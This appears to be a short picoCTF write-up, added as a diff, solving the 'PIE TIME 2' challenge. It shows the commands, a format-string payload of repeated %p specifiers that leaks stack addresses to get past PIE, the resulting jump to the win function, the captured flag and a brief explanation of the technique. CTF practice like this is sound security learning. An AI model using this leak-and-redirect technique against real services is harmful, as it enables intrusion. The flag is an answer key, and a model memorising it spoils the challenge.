@@ -1,0 +1,16 @@
+krishna282-picoctf@webshell:~/PIE-TIME-2$ cat Challenge-491-solution 
+wget https://challenge-files.picoctf.net/c_rescued_float/a46e1331e4c897a4bed0f61714f2897d3aeba658ca3cc54e39f213bff453b495/vuln.c
+wget https://challenge-files.picoctf.net/c_rescued_float/a46e1331e4c897a4bed0f61714f2897d3aeba658ca3cc54e39f213bff453b495/vuln
+
+$ readelf -s vuln | grep win
+    69: 000000000000136a   150 FUNC    GLOBAL DEFAULT   16 win
+
+nc rescued-float.picoctf.net 49810
+Enter your name:AAAA-%p-%p-%p-%p-%p-%p-%p-%p-%p-%p-%p-%p-%p-%p-%p-%p-%p-%p
+AAAA-0x57f6acc562a1-(nil)-0x57f6acc562db-0x7ffe962c0ac0-0x7c-0x7bb5e1afb238-0x7bb5e1aed6a0-0x2d70252d41414141-0x70252d70252d7025-0x252d70252d70252d-0x2d70252d70252d70-0x70252d70252d7025-0x252d70252d70252d-0x2d70252d70252d70-0x7ffe000a7025-0x57f686e681c0-0x904597919d75de00-0x7ffe962c0b20
+ enter the address to jump to, ex => 0x12345: 0x57f686e6836a
+You won!
+picoCTF{p13_5h0u1dn'7_134k_c9a04879}
+
+
+You exploit format string vulnerability as printf is printing a user provided string, we pass a string like this - AAAA-%p-%p-%p-%p-%p-%p-%p-%p-%p-%p-%p-%p-%p-%p-%p-%p-%p-%p - to print the stack, the AAAA helps us look for a series of 41 (ASCII value for A, 41 is hex, 65 in decimail) and have to go past a bunch "-%p" looking for an address that is in lower address space and replace the last 3 letters (offset) of the win function we derived from using readelf on the binary we downloaded.
